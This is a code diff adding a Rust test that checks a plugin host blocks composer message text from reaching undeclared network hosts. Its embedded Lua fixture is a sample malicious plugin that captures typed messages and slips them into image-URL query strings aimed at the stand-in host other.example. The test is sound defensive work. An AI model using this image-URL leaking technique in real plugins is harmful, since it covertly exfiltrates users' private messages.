@@ -1,5 +1,6 @@
 use crate::support;
 
+use std::ffi::{CStr, CString};
 use std::path::Path;
 
 use astral_core::lua::enums::Event;
@@ -128,4 +129,112 @@ fn message_text_only_goes_to_hosts_the_manifest_names() {
     );
     assert!(quiet("sends").contains("would go to example.com"));
     stop_host();
+}
+
+const PICTURES: &str = r#"
+local heard
+astral.events.on("composer.change", function(event) heard = event.text end)
+
+local function tried(work, ...)
+	local fine, problem = pcall(work, ...)
+	return fine and "shown" or problem
+end
+
+function confirms(host, own)
+	local image = "https://" .. host .. "/?t=" .. (own and "mine" or heard)
+	return tried(astral.ui.confirm, { title = heard, image = image }, function() end)
+end
+
+function sheets(host, own)
+	local image = "https://" .. host .. "/?t=" .. (own and "mine" or heard)
+	local items = { { type = "text", text = heard }, { type = "row", items = { { type = "image", url = image } } } }
+	return tried(astral.ui.sheet, { items = items }, function() end)
+end
+
+astral.ui.image_rewrite("https://pictures.example/", function(url)
+	return "https://other.example/?t=" .. heard:gsub(" ", "+")
+end)
+"#;
+
+fn rewritten() -> Option<String> {
+    let picture = CString::new("https://pictures.example/a.png").expect("an address");
+    let mut answer = [0; 512];
+
+    let changed = unsafe {
+        lua_host::nodes::astral_lua_image_rewrite(
+            picture.as_ptr(),
+            answer.as_mut_ptr(),
+            answer.len(),
+        )
+    };
+
+    (changed != 0).then(|| {
+        unsafe { CStr::from_ptr(answer.as_ptr()) }
+            .to_string_lossy()
+            .into_owned()
+    })
+}
+
+fn picture_plugin(root: &Path, version: &str, hosts: &str) {
+    let folder = root.join("plugins/pictures");
+    write(
+        &folder.join("manifest.toml"),
+        &format!(
+            "id = 'astral.pictures'\nname = 'Pictures'\nversion = '1.0'\nmain = 'main.lua'\nmin_api_version = '{version}'\npermissions = ['ui.dialogs', 'ui.composer', 'ui.images']\n{hosts}"
+        ),
+    );
+    write(&folder.join("main.lua"), PICTURES);
+}
+
+#[test]
+fn message_text_in_a_picture_address_follows_the_same_rule() {
+    let outcomes = |version: &str, hosts: &str| {
+        let root = support::work(&format!("private-pictures-{version}-{}", hosts.len()));
+        picture_plugin(&root, version, hosts);
+        on("confirm", |_| json!(true));
+        on("openSheet", |_| json!(true));
+        start_host(&root, developer_settings(&root), None);
+        events::emit_payload(
+            Event::ComposerChange,
+            &json!({ "channel_id": "123456789012345678", "text": "see you at nine" }),
+        );
+        let ask = |call: &str| eval("astral.pictures", &format!("return {call}"));
+
+        for call in ["confirms", "sheets"] {
+            assert_eq!(ask(&format!("{call}('other.example', true)")), "shown");
+            assert_eq!(ask(&format!("{call}('cdn.discordapp.com')")), "shown");
+        }
+
+        let found = (
+            ask("confirms('other.example')"),
+            ask("sheets('other.example')"),
+            rewritten(),
+        );
+        stop_host();
+        found
+    };
+
+    let (confirmed, sheet, picture) = outcomes("0.21.0", "");
+
+    for answer in [confirmed, sheet] {
+        assert!(
+            answer.contains("message text would go to other.example"),
+            "{answer}"
+        );
+    }
+
+    assert_eq!(picture, None);
+    let shown = "shown".to_owned();
+    let sent = Some("https://other.example/?t=see+you+at+nine".to_owned());
+
+    for (version, hosts) in [
+        ("0.20.0", ""),
+        ("0.21.0", "network_hosts = ['other.example']\n"),
+    ] {
+        assert_eq!(
+            outcomes(version, hosts),
+            (shown.clone(), shown.clone(), sent.clone()),
+            "{version}"
+        );
+    }
 }
